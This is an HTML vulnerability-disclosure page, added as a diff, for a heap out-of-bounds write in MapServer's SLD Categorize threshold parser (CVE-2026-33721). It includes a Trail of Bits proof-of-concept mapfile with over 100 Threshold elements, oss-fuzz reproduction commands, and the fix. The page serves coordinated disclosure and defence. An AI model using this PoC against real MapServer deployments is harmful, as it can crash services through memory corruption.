@@ -1,0 +1,172 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ANT-2026-9SZMPW41 · mapserver</title>
+<link rel="icon" type="image/x-icon" href="/anthropic-serve/favicon.ico">
+<script>(function(){try{var t=localStorage.getItem("cvd_theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t);}catch(e){}})();</script>
+<link rel="stylesheet" href="../assets/site.css">
+<link rel="stylesheet" href="../assets/ledger.css">
+</head>
+<body>
+<main>
+<h1>ANT-2026-9SZMPW41 · mapserver</h1>
+<nav class="site-nav muted">
+<a href="../index.html">Overview</a>  ·
+<a href="../ledger/index.html">Ledger</a>  ·
+<a href="../archive/index.html">Archive</a>  ·
+<a href="../about/index.html">About</a>  <span class="theme-toggle">
+    <button type="button" data-set-theme="light">Light</button>
+    <button type="button" data-set-theme="dark">Dark</button>
+    <button type="button" data-set-theme="system">System</button>
+  </span>
+</nav>
+<h2>
+  oob-write
+  <span class="sev-badge sev-medium">medium</span>
+</h2>
+
+<p class="id-badges">
+  <a class="id-badge" href="https://nvd.nist.gov/vuln/detail/CVE-2026-33721">CVE-2026-33721</a>
+</p>
+
+<p class="sev-compare">
+  <span class="sev-compare-label">Severity</span>
+  <span class="sev-compare-item">Claude <span class="sev-chip sev-medium">medium</span></span>
+  <span class="sev-compare-sep">·</span>
+  <span class="sev-compare-item">Security research firm <span class="sev-chip sev-medium">medium</span></span>
+  <span class="sev-compare-sep">·</span>
+  <span class="sev-compare-item">Maintainer <span class="sev-chip sev-unknown">-</span></span>
+</p>
+
+<p class="attribution">Discovered by
+<span class="model-chip">Claude Mythos Preview</span></p>
+
+
+<div class="marker">REPORT</div>
+<p class="section-intro">Anthropic's analysis. Disclosure to the maintainer was performed by Trail of Bits.</p>
+<div class="report-body" tabindex="0"><h1>ANT-2026-9SZMPW41: Heap buffer overflow in SLD categorize threshold parsing due to wrong counter variable in reallocation guard</h1>
+<p>While parsing Threshold entries in an SLD Categorize expression, the code grows a heap array to hold parsed thresholds, but the bounds check guarding the realloc uses the wrong counter variable. As a result the buffer is not enlarged when it should be, and subsequent threshold entries are written past the end of the allocation. An attacker who can supply an SLD document with many Threshold elements can trigger an out-of-bounds heap write.</p>
+<h2>Target</h2>
+<p><strong>Project:</strong> mapserver<br>
+<strong>Discovery:</strong> static analysis — not yet dynamically reproduced  </p>
+<h2>Technical Details</h2>
+<p>The reallocation guard compares against a different counter than the one actually used to index/increment into the thresholds array, so the realloc branch is never (or not correctly) taken as thresholds accumulate. Writes then proceed past the allocated heap block. No ASAN output was provided in the report.</p>
+<h2>Reproduction</h2>
+<p>This finding was identified by static analysis and has not yet been dynamically reproduced. The Technical Details section above describes the code path; a trigger input is not included.</p>
+<p><em>[No reproducer or sanitizer output attached — request from security-cvd@anthropic.com if needed.]</em></p>
+<h2>Acknowledgement</h2>
+<p>This vulnerability was discovered by Claude, Anthropic's AI assistant, and triaged by the Anthropic security team in collaboration with Anthropic Research. Please direct questions to security-cvd@anthropic.com and reference ANT-2026-9SZMPW41.</p>
+<hr>
+<p><strong>Reference:</strong> ANT-2026-9SZMPW41<br>
+<strong>Anthropic CVD Policy:</strong> https://www.anthropic.com/coordinated-vulnerability-disclosure</p></div>
+
+<div class="marker">SECURITY RESEARCH FIRM ANALYSIS</div>
+<p class="section-intro">Triage and disclosure were performed by Trail of Bits. The writeup below is the document the firm sent to the maintainer.</p>
+<dl class="vendor-analysis">
+<dt>Verdict</dt><dd><span class="verdict-chip verdict-tp">true positive</span></dd><dt>Severity</dt><dd class="sev-medium">medium</dd></dl>
+<div class="report-body" tabindex="0"><h3>Summary</h3>
+<p>A heap-buffer-overflow write in MapServer’s SLD (Styled Layer Descriptor) parser lets a remote, unauthenticated attacker crash the MapServer process by sending a crafted SLD with more than 100 Threshold elements inside a ColorMap/
+  Categorize structure (commonly reachable via WMS GetMap with SLD_BODY).</p>
+<h3>Details</h3>
+<p>MapServer’s SLD parser in msSLDParseRasterSymbolizer (src/mapogcsld.cpp, around the Categorize parsing logic) allocates papszThresholds for 100 entries (nMaxThreshold = 100) and appends one char* per  element while incrementing nThresholds, but the growth check mistakenly tests nValues == nMaxThreshold (where nValues counts  nodes) instead of nThresholds == nMaxThreshold; when an SLD ColorMap/Categorize contains more than 100  elements, the code keeps writing past the end of the heap-allocated pointer array (an out-of-bounds 8-byte pointer write per extra element), leading to an ASAN heap-buffer-overflow and typically a remote crash/denial-of-service when attacker-controlled SLD is parsed (for example via WMS GetMap with SLD_BODY, depending on deployment configuration).</p>
+<h3>PoC</h3>
+<pre tabindex="0"><code>MAP
+NAME &quot;x&quot;
+CONFIG &quot;MS_ERRORFILE&quot; &quot;/tmp/evilsld.xml&quot;
+OUTPUTFORMAT
+NAME &quot;&lt;StyledLayerDescriptor&gt;&lt;NamedLayer&gt;&lt;Name&gt;x&lt;/Name&gt;&lt;UserStyle&gt;&lt;FeatureTypeStyle&gt;&lt;Rule&gt;&lt;RasterSymbolizer&gt;&lt;ColorMap&gt;&lt;Categorize&gt;&lt;Value&gt;aaaaaaaaaaaa&lt;/Value&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;&quot;
+DRIVER &quot;AGG/PNG&quot;
+IMAGEMODE RGB
+TRANSPARENT ON
+END
+OUTPUTFORMAT
+NAME &quot;&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;Threshold&gt;1&lt;/Threshold&gt;&lt;/Categorize&gt;&lt;/ColorMap&gt;&lt;/RasterSymbolizer&gt;&lt;/Rule&gt;&lt;/FeatureTypeStyle&gt;&lt;/UserStyle&gt;&lt;/NamedLayer&gt;&lt;/StyledLayerDescriptor&gt;&quot;
+DRIVER &quot;AGG/PNG&quot;
+IMAGEMODE RGB
+TRANSPARENT ON
+END
+CONFIG &quot;MS_ERRORFILE&quot; &quot;stderr&quot;
+LAYER
+NAME &quot;test&quot;
+TYPE POINT
+STYLEITEM &quot;sld:///tmp/evilsld.xml&quot;
+END
+END
+</code></pre>
+<p>Reproduce with</p>
+<pre tabindex="0"><code>  export OSS_FUZZ_DIR=&quot;$HOME/src/oss-fuzz&quot;
+  git clone https://github.com/google/oss-fuzz.git &quot;$OSS_FUZZ_DIR&quot;
+  cd &quot;$OSS_FUZZ_DIR&quot;
+  python3 infra/helper.py build_fuzzers --sanitizer address mapserver
+  python3 infra/helper.py reproduce mapserver mapfuzzer poc.bin
+</code></pre>
+<h3>Fix (idea)</h3>
+<pre tabindex="0"><code class="language-diff">  --- a/src/mapogcsld.cpp
+  +++ b/src/mapogcsld.cpp
+  @@ -2894,7 +2894,7 @@
+           } else if (strcasecmp(psNode-&gt;pszValue, &quot;Threshold&quot;) == 0) {
+             papszThresholds[nThresholds] = psNode-&gt;psChild-&gt;pszValue;
+             nThresholds++;
+  -          if (nValues == nMaxThreshold) {
+  +          if (nThresholds == nMaxThreshold) {
+               nMaxThreshold += 100;
+               papszThresholds = (char **)msSmallRealloc(
+                   papszThresholds, sizeof(char *) * nMaxThreshold);
+</code></pre>
+<h3>Impact</h3>
+<p>Memory corruption (heap out-of-bounds write in a pointer array). Deployments that parse attacker-controlled SLD (commonly WMS users if SLD_BODY is accepted/enabled).</p>
+<h3>Background</h3>
+<p>Anthropic is conducting research into the use of large language models for automated vulnerability discovery in open source software. As part of that work, Anthropic used Claude to scan a set of widely used open source projects for security issues. Anthropic then engaged Trail of Bits to independently triage, manually validate, and develop patches for the findings. This issue has been reviewed and confirmed by human security researchers at Trail of Bits.</p></div>
+
+
+
+
+
+<div class="marker">TIMELINE</div>
+<p class="section-intro">Recorded dates, in order.</p>
+<div class="figure">
+  <ol class="timeline">
+    <li class="timeline-pt">
+      <span class="timeline-dot"></span>
+      <span class="timeline-date">2026-03-29</span>
+      <span class="timeline-label">Discovered or logged</span>
+    </li>
+    <li class="timeline-pt">
+      <span class="timeline-dot"></span>
+      <span class="timeline-date">2026-05-07</span>
+      <span class="timeline-label">Sent to maintainer</span>
+    </li>
+    <li class="timeline-pt">
+      <span class="timeline-dot"></span>
+      <span class="timeline-date">2026-05-07</span>
+      <span class="timeline-label">Maintainer acknowledged</span>
+    </li>
+    <li class="timeline-pt">
+      <span class="timeline-dot"></span>
+      <span class="timeline-date">2026-05-07</span>
+      <span class="timeline-label">Patch released</span>
+    </li>
+    <li class="timeline-pt">
+      <span class="timeline-dot"></span>
+      <span class="timeline-date">2026-05-20</span>
+      <span class="timeline-label">Publicly revealed</span>
+    </li>
+  </ol>
+</div>
+
+<div class="marker">PROVENANCE</div>
+<p class="kicker">Revealed 2026-05-20 07:40 UTC</p>
+</main>
+<footer>
+  <p>Anthropic Frontier Red Team</p>
+  <p>Snapshot generated at 2026-12-05 01:38 UTC</p>
+  <p>Dates and times are in UTC</p>
+  <p>Archived snapshots remain available at their dated paths so any figure can be verified against the page that was live on that date</p>
+  <p><a href="../data/payload.json">payload.json</a></p>
+</footer>
+<script src="../assets/figures.js" data-root="../"></script>
+<script src="../assets/ledger.js"></script>
+</body>
+</html>
